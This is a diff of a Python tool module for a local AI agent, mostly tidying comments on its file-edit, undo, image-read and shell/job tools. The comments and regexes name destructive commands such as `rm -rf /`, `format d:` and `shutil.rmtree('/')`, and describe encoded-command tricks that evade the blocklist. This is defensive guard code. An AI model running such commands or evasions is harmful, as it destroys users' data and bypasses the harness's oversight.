+            # RESOLVE the key, not just un-prefix it. An entry
             # recorded through a junction (`ws\link\x`, physically outside) is
             # lexically inside the workspace, so a lexical test accepts it and
             # the restore then writes outside through the link.
@@ -3263,14 +3258,13 @@ def _undo_last_change(args, ctx):
         # let the session make outside the workspace has to be undoable, or the
         # grant creates changes nothing can take back.
         p = _ws_path(ctx, raw, grant="write")
-        # ODR-1: undo restores a file, which is a write like any other.
+        # Undo restores a file, which is a write like any other.
         _refuse_persistence_write(p, ctx)
         entry = idx.get(str(p))
         if entry is None:
             return f"error: no recorded change for {raw}"
         key = str(p)
     else:
-        # AUDIT F8: docs/audit-2026-09-04-full.md
         if not str(ctx.get("workspace") or "").strip():
             return ("error: no workspace folder is set for this chat, so "
                     "there is no way to tell which project the newest change "
@@ -3282,7 +3276,7 @@ def _undo_last_change(args, ctx):
                     "index covers the whole install). Pass `path` if you "
                     "meant a specific file")
         p = Path(key)
-        # ODR-1: the no-path branch writes too, and its key comes from the undo
+        # The no-path branch writes too, and its key comes from the undo
         # index (which the workspace watcher also feeds), so it needs the same
         # refusal as the named branch above.
         _refuse_persistence_write(p, ctx)
@@ -3293,7 +3287,7 @@ def _undo_last_change(args, ctx):
     try:
         current = p.read_bytes() if p.is_file() else None
         restored = snap.read_bytes()
-        # AUDIT F9: the slot is a deterministic filename in a shared folder,
+        # The slot is a deterministic filename in a shared folder,
         # so a snapshot that no longer weighs what was recorded is a torn or
         # foreign one. Restoring it would destroy a file that is currently
         # whole — refuse instead, and leave the swap slot alone.
@@ -3302,7 +3296,7 @@ def _undo_last_change(args, ctx):
             # Naming the slot matters. The index and the snapshot can disagree
             # for an innocent reason — the snapshot landed and the index write
             # that followed did not — and in that case the bytes sitting in the
-            # slot are exactly what the owner wants back. Refusing without
+            # slot are exactly what the user wants back. Refusing without
             # saying where they are turns a recoverable state into one the tool
             # has made unrecoverable, which is the opposite of this tool's job.
             return (f"error: the saved version of {_unlong(p)} is "
@@ -3314,7 +3308,7 @@ def _undo_last_change(args, ctx):
         p.write_bytes(restored)
         if current is not None:
             _atomic_bytes(snap, current)       # swap → undo is redoable
-            # AUDIT F9: re-read the index INSIDE the lock before writing it.
+            # Re-read the index INSIDE the lock before writing it.
             # An atomic replace prevents a torn file, not a lost update: an
             # entry that another turn's write_file recorded between this
             # function's read at the top and this write would be silently
@@ -3327,7 +3321,7 @@ def _undo_last_change(args, ctx):
                 live[key] = ent
                 _write_undo_index(d, live)
         # the full path, not p.name: one index spans every project, and a
-        # basename tells the owner nothing about which folder was touched
+        # basename tells the user nothing about which folder was touched
         return (f"restored {_unlong(p)} to the previous version "
                 f"({len(restored)} bytes). Call undo_last_change again to "
                 "swap back if this was wrong.")
@@ -3406,7 +3400,7 @@ def _flexible_find(text: str, old: str):
 # lightly REWRITES words while quoting (swaps a synonym, drops a filler).
 # String matching cannot heal word changes; bounded fuzzy matching can
 # (Aider ships the same for the same reason).
-# 2026-07-22: 0.85 was still rejecting real quotes on the owner's prose, so it
+# 2026-07-22: 0.85 was still rejecting real quotes on the user's prose, so it
 # drops to 0.75 — with the uniqueness MARGIN raised in step, because the looser
 # the accept bar, the more the "did it beat every other candidate" test is what
 # stops a wrong region being rewritten. The margin is the real safety property
@@ -3494,7 +3488,7 @@ def _word_affinity(old_words: list[str], line: str) -> float:
     quote compared against a 60-character line scores near zero even when one
     of its two words is sitting right there. That is why a short `old` used to
     fall past every rung to a bare "wasn't found EXACTLY" with no region shown
-    (live 2026-08-18: 37 of 37 short drifted quotes on the owner's character
+    (live 2026-08-18: 37 of 37 short drifted quotes on the user's character
     sheet produced no hint at all, and the model burned three calls guessing).
 
     Scoring per WORD instead removes the length bias, and matching each word
@@ -3593,13 +3587,13 @@ def _edit_file_locked(args, ctx):
         denied = _credential_path_reason(_unlong(p), ctx)
         if denied:
             return f"error: refusing to edit {p} — {denied}"
-    # ODR-1: edit_file is the other way a model authors a persistence file
+    # `edit_file` is the other way a model authors a persistence file
     # (and the way it MODIFIES one it could not create). Same refusal as
     # write_file, on the same resolved path.
     _refuse_persistence_write(p, ctx)
     if not p.is_file():
         return f"error: no such file: {args.get('path')}"
-    # R3-TOOL-6: the same ceiling `read_file` enforces, for the same reason.
+    # The same ceiling `read_file` enforces, for the same reason.
     #
     # `_edit_file_locked` reads the whole file, and `_snapshot_before_write`
     # reads it AGAIN for the undo diff — so a 10 GB log or a stray .gguf in the
@@ -3661,7 +3655,7 @@ def _edit_file_locked(args, ctx):
             return (f"error: line range {s}-{e} runs past the end — "
                     f"{args.get('path')} has {count} lines. Call read_file "
                     "with numbered=true to see the real numbers.")
-        # AUDIT F9: only promise the undo the snapshot actually wrote
+        # Only promise the undo the snapshot actually wrote
         saved = _snapshot_before_write(p, ctx)
         lines[s - 1:e] = new.split("\n")
         _put("\n".join(lines))
@@ -3719,7 +3713,7 @@ def _edit_file_locked(args, ctx):
     # decisively similar AND unique — never a guess between candidates.
     span, ratio, region = _fuzzy_region(text, old)
     if span is not None:
-        saved = _snapshot_before_write(p, ctx)      # AUDIT F9
+        saved = _snapshot_before_write(p, ctx)
         _put(text[:span[0]] + new + text[span[1]:])
         return (f"edited {args.get('path')} (note: your 'old' wording "
                 f"differed slightly from the file — matched the closest "
@@ -3852,7 +3846,7 @@ def _read_file(args, ctx):
     #
     # Keyed on the RESOLVED path plus mtime and size, so a read after a write
     # returns the new content, and on offset/limit so paging still works, and on
-    # `numbered` because that call returns DIFFERENT text (AUDIT 05-5): without
+    # `numbered` because that call returns DIFFERENT text: without
     # it the numbered re-read of unchanged bytes was refused as "already read",
     # leaving the model without the handle edit_file(start_line=…) needs.
     seen = ctx.get("_reads")
@@ -4020,7 +4014,7 @@ def _sample_files(args, ctx):
         n = max(1, min(int(args.get("count", 20) or 20), 50))
     except (TypeError, ValueError):
         n = 20
-    # AUDIT F04-5 + 14-1: containment is tested on (directory, name) — the
+    # Containment is tested on (directory, name) — the
     # directory is already known to be inside the root and a scandir name can
     # never contain a separator, so only a symlink entry can point out, and only
     # symlinks pay the resolve(). The old per-file x.resolve() ran for every
@@ -4051,9 +4045,9 @@ def _sample_files(args, ctx):
     body = "\n".join(f"  [{i}] {x}" for i, x in enumerate(picked, 1))
     # Deliberately NOT written as `view_sample()`: a weak model copies
     # callable-looking text out of tool output and emits it as prose instead of
-    # making the call (owner watched exactly that). Describe, don't demonstrate.
+    # making the call (seen in practice). Describe, don't demonstrate.
     #
-    # AUDIT 05-3: view_sample is gated needs="vision", so a text-only model
+    # view_sample is gated needs="vision", so a text-only model
     # cannot call it — naming it in this result is the prompt/tool-surface
     # disagreement prompt.py exists to stop. Give that model the same remedy
     # `prompt._REMEDY_TEXT_ONLY` gives instead.
@@ -4097,7 +4091,7 @@ def _write_file(args, ctx):
 # How similar two filenames must be before we mention one while creating the
 # other. Live 2026-08-18: the model wrote chapter 3 twice under names differing
 # by a single character (Chapter_03_Jeegisha.txt / Chapter_03_Jegisha.txt) and
-# nothing said a word, leaving the owner's chapter split across two files. The
+# nothing said a word, leaving the user's chapter split across two files. The
 # tools were behaving correctly — write_file echoes the path it was given and
 # find_files lists what matches — but "correct" is not the same as "helpful"
 # when the mistake costs a manuscript.
@@ -4152,7 +4146,7 @@ def _write_file_locked(args, ctx):
         denied = _credential_path_reason(_unlong(p), ctx)
         if denied:
             return f"error: refusing to write {p} — {denied}"
-    # ODR-1: `_ws_path` checks containment only, and the product default
+    # `_ws_path` checks containment only, and the product default
     # workspace is the home directory — so this refusal is what stops a
     # relative `AppData/Roaming/.../Startup/x.cmd` from becoming persistence.
     # It runs BEFORE mkdir, so a refused write creates no directory either.
@@ -4180,7 +4174,7 @@ def _write_file_locked(args, ctx):
         # chapter, then a second call silently replaced it with 8,766 chars —
         # "wrote 8766 chars" gave it no way to notice it had just destroyed
         # its own draft. The replaced size is the signal.
-        # AUDIT F9: the recovery half of it is only true when the snapshot
+        # The recovery half of it is only true when the snapshot
         # landed. Naming undo_last_change after a failed snapshot sends the
         # model to restore a version from two edits ago and call it a success.
         recovery = ("If that was a mistake, call undo_last_change to restore "
@@ -4205,7 +4199,7 @@ def _write_file_locked(args, ctx):
 # overwritten (collision-safe renaming).
 
 def _move_source_parent_gate(ctx, p: Path) -> None:
-    """ODR-3: a MOVE deletes its source, so the source's parent is a WRITE.
+    """A MOVE deletes its source, so the source's parent is a WRITE.
 
     `_read_path` gates the source itself as a READ, so an absolute source only
     ever needed `allow_absolute_reads`. Removing it is the other capability, and
@@ -4230,10 +4224,10 @@ def _move_source_parent_gate(ctx, p: Path) -> None:
 def _transfer_sources(args, ctx, move: bool = False) -> tuple[list, list, list]:
     """(found, errors, notes). The notes are the "asked X / used Y" corrections
     `_fuzzy_file` made — they used to be computed and then dropped on the floor
-    here, so a misfiled chapter arrived with no explanation (AUDIT F34).
+    here, so a misfiled chapter arrived with no explanation.
 
     `move=True` additionally requires each source's parent to pass the write
-    gate — see `_move_source_parent_gate` (ODR-3)."""
+    gate — see `_move_source_parent_gate`."""
     paths = args.get("paths") or []
     if isinstance(paths, str):
         paths = [paths]
@@ -4274,7 +4268,7 @@ def _transfer_sources(args, ctx, move: bool = False) -> tuple[list, list, list]:
         if _stat_ok(p, "is_file"):
             if move:
                 # the file's directory is where the removal lands — same write
-                # boundary as the destination (ODR-3)
+                # boundary as the destination
                 try:
                     _move_source_parent_gate(ctx, p)
                 except ValueError as e:
@@ -4325,7 +4319,7 @@ def _do_transfer(args, ctx, move: bool):
     for src in srcs:
         try:
             target = _free_name(dest, src.name)
-            # ODR-1b: `_write_path` vetted the FOLDER; the file shapes
+            # `_write_path` vetted the FOLDER; the file shapes
             # (`.bashrc`, `.gitconfig`, ...) are only visible on the file itself.
             _refuse_persistence_write(target, ctx)
             if target.name != src.name:
@@ -4401,11 +4395,11 @@ def _resolve_image(ps: str, ctx: dict) -> tuple:
 
     The correction note is RETURNED, not appended to a module-level list: two
     concurrent image calls run as separate tasks under serve.py's semaphore and
-    used to clear and drain each other's notes (AUDIT F38)."""
+    used to clear and drain each other's notes."""
     ps = str(ps).strip().strip('"').strip("'")
     if not ps:
         return None, "empty path", ""
-    # R3-TOOL-5: refuse a control byte before any path work. The refusal is
+    # Refuse a control byte before any path work. The refusal is
     # defused like every other message, and it has to come FIRST: `Path.resolve`
     # on a NUL raises `ValueError: embedded null character in path`, and this
     # function's own error strings embed the path the model gave — so the
@@ -4415,7 +4409,7 @@ def _resolve_image(ps: str, ctx: dict) -> tuple:
         return None, _defuse_control_bytes(f"no such file: {ps}"), ""
     p = Path(ps)
     if not p.is_absolute() or ctx.get("profile") == "confined":
-        # AUDIT F04-6: the profile was consulted by _read_path but not here, so
+        # The profile was consulted by _read_path but not here, so
         # a confined run could view_image("C:\\Users\\...\\private.png") and have
         # the bytes base64'd into the conversation — a read the profile exists to
         # refuse, and one read_file/view_images under the same profile rejected.
@@ -4426,7 +4420,7 @@ def _resolve_image(ps: str, ctx: dict) -> tuple:
     elif (str(ctx.get("workspace") or "").strip()
           and not _inside_workspace(ctx, p.resolve())
           and not _absolute_reads_allowed(ctx)):
-        # R3-TOOL-5: an absolute path in a NON-confined profile skipped both
+        # An absolute path in a NON-confined profile skipped both
         # `_ws_path` and the reads grant, so this was the one read path that
         # ignored `allow_absolute_reads` — while `view_images(folder=...)`,
         # `list_directory` and `read_file` all enforced it. A prompt-injected
@@ -4447,7 +4441,7 @@ def _resolve_image(ps: str, ctx: dict) -> tuple:
                       "disabled for this chat — enable 'read outside the "
                       "workspace' on the session, or pass a path relative to "
                       "the workspace"), ""
-    # ODR-6: resolve BEFORE the denylist below. It was applied to the UNRESOLVED
+    # Resolve BEFORE the denylist below. It was applied to the UNRESOLVED
     # path, so `C:\Users\dev\x\..\.rigma\<f>.png` spelled no denied directory
     # while the OS opened the one inside it, and `Google\x\..\Chrome\` walked
     # past the browser-profile regex; an 8.3 short name or a junction hides the
@@ -4483,12 +4477,12 @@ def _resolve_image(ps: str, ctx: dict) -> tuple:
     # with the SAME "no such file" a genuinely missing file gets.
     if not _stat_ok(p, "is_file"):
         return None, f"no such file: {ps}" + _candidates(p), ""
-    # AUDIT R3-7: this branch never consulted the credential denylist, so an
+    # This branch never consulted the credential denylist, so an
     # image inside `.ssh`, a browser profile or Rigma's own state dir was the
-    # one read the 13-2 fix did not cover — the grant is irrelevant to it, and
+    # one read the grant check did not cover — the grant is irrelevant to it, and
     # the two image modes disagreed with `view_images(folder=…)`, which goes
     # through `_read_path` and refuses.
-    # ODR-6 / ODR-6-residual: `_unlong`, because the denylist's state-dir test is
+    # `_unlong`, because the denylist's state-dir test is
     # `p.is_relative_to(rigma_home())` and `\\?\C:\...` is not relative to the
     # unprefixed root — a >=260-char image path reaches here `\\?\`-prefixed from
     # `_ws_path`, so the state-dir rule would otherwise slip through even now
@@ -4541,7 +4535,7 @@ def _view_image(args, ctx):
         return f"error: {err}"
     # the sentinel already carries an optional note after a NUL (serve.py splits
     # on it) — so a corrected filename reaches the model here too, not only in
-    # the batch tool (AUDIT F38).
+    # the batch tool.
     return IMAGE_SENTINEL + str(p) + ("\x00" + note if note else "")
 
 
@@ -4666,7 +4660,7 @@ def heal_python_escapes(code: str) -> tuple[str, int]:
     The model writes  print('a\\nb')  with one backslash in its JSON `code`
     argument. JSON decodes that to a real newline, so the source arrives as
     two lines and the literal is unterminated. This is the single most common
-    python failure on a local model (owner report 2026-07-21) and it is
+    python failure on a local model (seen 2026-07-21) and it is
     mechanically detectable: compile() says exactly which line opened a
     literal it never closed, so rejoin that line with the next one and put
     the escape back.
@@ -4722,7 +4716,7 @@ def _run_python(args, ctx):
                 "string like 'a\\nb', write the backslash TWICE in the JSON "
                 "argument ('a\\\\nb') — a single backslash becomes a real "
                 "newline and splits the literal.")
-    # AUDIT 13-3: same gate as the shell tools (confirmation + profile).
+    # Same gate as the shell tools (confirmation + profile).
     allowed, why = exec_decision(code, ctx, python_src=code)
     if not allowed:
         return f"error: {why}"
@@ -4754,7 +4748,7 @@ def _run_shell(args, ctx):
         tmo = max(1, min(int(args.get("timeout", 30) or 30), 300))
     except (TypeError, ValueError):
         tmo = 30
-    # AUDIT 13-3: the gate (confirmation + profile) is the enforcement; the
+    # The gate (confirmation + profile) is the enforcement; the
     # regex inside exec_decision is only an advisory refusal of the literal form.
     allowed, why = exec_decision(cmd, ctx)
     if not allowed:
@@ -4778,7 +4772,7 @@ def _run_shell(args, ctx):
 _JOBS: dict[int, dict] = {}
 _JOB_MAX_BUF = 64_000        # chars of rolling output kept per job
 _JOB_LIMIT = 8               # concurrent jobs — a runaway-spawn backstop
-# AUDIT 05-4: `_JOBS` is never popped, so every finished Popen plus its output
+# `_JOBS` is never popped, so every finished Popen plus its output
 # window was retained for the server's uptime and `job_output` with no id
 # returned one line per retained job. Keep the most recent few finished records
 # (so a just-finished job's exit code is still reachable) and evict the rest.
@@ -4838,11 +4832,11 @@ def _job_tail(job: dict, n: int = 4000) -> str:
 
 
 def _job_watch(job: dict, jid: int) -> None:
-    """Report a background job's exit on the terminal (owner request 2026-10-23).
+    """Report a background job's exit on the terminal (2026-10-23).
 
     `job_output` is how the MODEL learns a job finished, and it only answers
     when asked. A job that exited while nobody was asking therefore left the
-    console completely silent: the owner could not tell a job still running from
+    console completely silent: the user could not tell a job still running from
     one that had died ten minutes ago, and `start_job`'s "it runs in the
     background" was the last thing the terminal ever said about it.
 
@@ -4876,7 +4870,7 @@ def _start_job(args, ctx):
     cmd = str(args.get("command", ""))
     if not cmd.strip():
         return "error: `command` is required"
-    # AUDIT 13-3: same gate as run_shell (confirmation + profile).
+    # Same gate as run_shell (confirmation + profile).
     allowed, why = exec_decision(cmd, ctx)
     if not allowed:
         return f"error: {why}"
@@ -4894,15 +4888,15 @@ def _start_job(args, ctx):
     except Exception as e:
         return f"error: could not start job: {e}"
     jid = max(_JOBS, default=0) + 1
-    # AUDIT 03-3: record WHO started this job. stop_run used to call
+    # Record WHO started this job. stop_run used to call
     # kill_all_jobs unconditionally, so pressing Stop on an autonomous run
-    # killed a model download the owner had started in a normal chat. An empty
+    # killed a model download the user had started in a normal chat. An empty
     # run_id means "a chat started it" and is never matched by a run.
     job = {"proc": proc, "chunks": deque(), "buflen": 0,
            "lock": threading.Lock(), "cmd": cmd[:500], "started": time.time(),
            "run_id": str(ctx.get("run_id") or "")}
     _JOBS[jid] = job
-    _prune_jobs()          # AUDIT 05-4: bound the table, never the live jobs
+    _prune_jobs()          # Bound the table, never the live jobs
     for stream, label in ((proc.stdout, "out"), (proc.stderr, "err")):
         threading.Thread(target=_job_pump, args=(job, stream, label),
                          daemon=True).start()
@@ -4910,7 +4904,7 @@ def _start_job(args, ctx):
     # The console's half of the same fact the model is told below: a background
     # job used to be invisible from the terminal, so "is anything happening?"
     # had no answer that did not involve opening the chat. Never the command
-    # itself: it can carry a `--token` (REVIEW-2026-11 serve-security-1).
+    # itself: it can carry a `--token`.
     _log.info("job %d started (pid %d, %d-char command)", jid, proc.pid,
               len(cmd))
     return (f"started job {jid} (pid {proc.pid}). It runs in the background — "
@@ -4966,23 +4960,22 @@ def _kill_job(args, ctx):
         return f"job {jid} already exited ({job['proc'].poll()})"
     # `_job_watch` prints the exit line and reads this flag the instant the
     # process dies - which is INSIDE `_kill_tree`, so the flag must be set
-    # before it, or a requested kill is logged as FAILED (REVIEW-2026-11
-    # serve-security-4).
+    # before it, or a requested kill is logged as FAILED.
     job["killed"] = True
     if _kill_tree(job["proc"].pid, job["proc"]):
         _log.warning("job %d kill requested (pid %d)", jid, job["proc"].pid)
         return f"job {jid} killed"
     job["killed"] = False
     # Say so rather than claim a kill nobody confirmed: the model, told the
-    # tree died, rebinds the same port and gets "address in use" (AUDIT F35).
+    # tree died, rebinds the same port and gets "address in use".
     return (f"error: could not confirm job {jid} (pid {job['proc'].pid}) "
             "stopped — it may still be running; check with job_output")
 
 
-# AUDIT 03-3: the ownership-filtered teardown. `stop_run` uses this so an
+# The ownership-filtered teardown. `stop_run` uses this so an
 # autonomous run's Stop cannot kill a job a normal chat started; the process
 # shutdown hook keeps `kill_all_jobs`, because at shutdown there is no "other"
-# owner left to protect.
+# job left to protect.
 def kill_jobs_for_run(run_id: str) -> int:
     """Kill the still-running background jobs STARTED BY `run_id`.
 
@@ -5010,7 +5003,6 @@ def kill_jobs_for_run(run_id: str) -> int:
     return killed
 
 
-# AUDIT F31: docs/audit-2026-09-04-full.md
 def kill_all_jobs() -> int:
     """Kill every still-running background job's process tree. Returns how
     many were killed.
@@ -5027,7 +5019,7 @@ def kill_all_jobs() -> int:
     Entries are LEFT in place: job_output must still be able to report the
     exit code of a job that was killed mid-run. The table is bounded by
     `_prune_jobs` at the next `start_job`, which keeps the newest few finished
-    records and drops older ones (AUDIT 05-4). Never raises — it runs on
+    records and drops older ones. Never raises — it runs on
     shutdown paths where an exception would strand the rest of the teardown."""
     killed = 0
     for job in list(_JOBS.values()):
@@ -5044,13 +5036,13 @@ def kill_all_jobs() -> int:
 
 
 # destructive system commands refused even when code-exec is allowed — these
-# protect against the MODEL's mistakes (a hallucinated `format`), not the owner.
+# protect against the MODEL's mistakes (a hallucinated `format`), not the user.
 # `format` matches only the drive-wiping form (`format d:`) — the bare word
 # false-positived on `git log --format=…` and PowerShell's Format-Table, and a
 # small model told "blocked — destructive" abandons a perfectly good approach
 # (the Python blocklist below learned this same lesson first).
 #
-# AUDIT F04-1/04-3: on win32 run_shell executes POWERSHELL, where `del`/`rd` are
+# On win32 run_shell executes POWERSHELL, where `del`/`rd` are
 # aliases that do not even accept `/s` — so the cmd.exe spellings this list was
 # written against are not the ones that run. `Remove-Item -Recurse -Force` and
 # `Stop-Computer` were both absent. The list now names the cmdlets, while
@@ -5058,7 +5050,7 @@ def kill_all_jobs() -> int:
 # destructive (a plain one is an ordinary delete, gated by the run profile), and
 # `format` still needs a drive.
 #
-# AUDIT F04-4: `rm -rf /` required the two flags adjacent and in that order, so
+# `rm -rf /` required the two flags adjacent and in that order, so
 # `rm -r -f /`, `rm --recursive --force /` and `rm -rf $HOME` all passed. The
 # flags are now matched as a set, in any order, long or short, against a rooted
 # target.
@@ -5074,7 +5066,7 @@ _BLOCKED_CMD = re.compile(
 # deletion verbs, blocked only under the no-delete run profile
 _DELETE_CMD = re.compile(
     r"(?i)(\b(del|erase|rm|rmdir|rd|remove-item|unlink)\b|"
-    # AUDIT F04-1: `ri` is PowerShell's alias for Remove-Item. Require a
+    # `ri` is PowerShell's alias for Remove-Item. Require a
     # following argument so the word inside a filename (`ri.tar`) is not a hit.
     r"\bri\s+(?=[-.\"'/\\$]))")
 
@@ -5083,7 +5075,7 @@ _DELETE_CMD = re.compile(
 # Python keyword. That blocked a real run. Python gets its own, narrower rules
 # keyed on destructive APIs rather than English words.
 #
-# AUDIT F04-2: the rmtree branch demanded a drive-letter root, so
+# The rmtree branch demanded a drive-letter root, so
 # `shutil.rmtree('/')` — the root of the current drive on Windows — and
 # `shutil.rmtree('.')` both passed, as did shelling out to the delete verbs the
 # shell list itself knows. A plain relative directory name is still allowed:
@@ -5100,7 +5092,7 @@ _DELETE_PY = re.compile(
     r"shutil\.(rmtree|move)|\.unlink\s*\(|\.rmdir\s*\(|send2trash)")
 
 
-# AUDIT 13-3: the regexes above are ADVISORY, not the boundary. They match
+# The regexes above are ADVISORY, not the boundary. They match
 # literal text, and the text handed to PowerShell is only the outer wrapper —
 # base64, `-EncodedCommand`, a nested interpreter or string concatenation all
 # decode to a destructive payload the regex never sees. So the enforcement is a
@@ -5114,7 +5106,7 @@ def _text_refusal(cmd, python_src, prof: str) -> str:
     last line before a spawn), because two copies of a rule set is how they
     drift apart.
 
-    AUDIT R3-4: the SHELL text is tested against the PYTHON rules as well.
+    The SHELL text is tested against the PYTHON rules as well.
     `run_shell` builds `powershell -Command <text>` on win32 and `<text>` is
     arbitrary, so `python -c "import shutil; shutil.rmtree('/')"` was judged by
     the cmd/PowerShell wordlist alone — the Python-specific rules
@@ -5203,7 +5195,7 @@ def _kill_tree(pid: int, proc=None, *, timeout: float = 3.0) -> bool:
 
     `taskkill /F /T` exits 0 even when its tree walk misses a re-parented
     grandchild, so the exit code is not a signal — poll the process instead.
-    Returns True only when the process is confirmed gone (AUDIT F35).
+    Returns True only when the process is confirmed gone.
 
     On POSIX the tree is reached with `killpg`, which is only safe for a child
     that was DETACHED into its own group (`start_new_session`). A caller that
@@ -5240,13 +5232,13 @@ def _kill_tree(pid: int, proc=None, *, timeout: float = 3.0) -> bool:
 def _signal_tree(pid: int, sig: int) -> None:
     """Signal `pid`'s process group — never RIGMA's own.
 
-    THE LEADER'S DEATH DOES NOT EMPTY ITS GROUP (DR4). A child spawned with
+    THE LEADER'S DEATH DOES NOT EMPTY ITS GROUP. A child spawned with
     `start_new_session` LEADS its own group, so its pgid == its pid, and that
     group outlives the leader: mcode's subagents inherit it, and a leader that
     exits on stdin EOF does not reap them. `os.getpgid(pid)` raises
     `ProcessLookupError` once the leader is reaped, and the old code treated
     that as "nothing left to signal" and returned — which is exactly how the
-    orphan B1b set out to fix survived a graceful exit. The pid is therefore
+    orphan this fix targets survived a graceful exit. The pid is therefore
     used as the group when the lookup fails, and `ProcessLookupError` from the
     signal itself (the group is genuinely empty) is not an error.
 
@@ -5314,7 +5306,7 @@ def _pid_alive(pid: int) -> bool:
 # _run_subprocess pipes stdout/stderr and used to call communicate(), which
 # holds the ENTIRE output in memory and only truncates afterwards — so
 # run_python(code="while True: print('x'*4096)") accumulated gigabytes inside
-# the server, on a box whose RAM is committed to the model (AUDIT F33). 256KB
+# the server, on a box whose RAM is committed to the model. 256KB
 # is 32x the 8000 chars ever shown, so no legitimate call can reach it.
 _SHELL_OUT_CAP = 256_000
 
@@ -5345,7 +5337,7 @@ def _read_capped(stream, sink: list, cap: int, overflow: list) -> None:
 
 
 def _run_subprocess(cmd, ctx, shell=False, python_src=None, timeout=30):
-    # The same advisory rules the gate used (AUDIT R3-4: one copy, so the two
+    # The same advisory rules the gate used (one copy, so the two
     # can never disagree about what the text says).
     why = _text_refusal(cmd, python_src, ctx.get("profile", "all"))
     if why:
@@ -5494,7 +5486,7 @@ def _set_method_prompt(args, ctx):
     _save_draft(d)
     note = ""
     if len(text) > 1200:
-        # measured on this owner's 35B: long imperative prompts produce
+        # measured on a 35B local model: long imperative prompts produce
         # deliberation spirals and empty replies
         note = (" (that is long for a local model — shorter and more "
                 "decisive works better)")
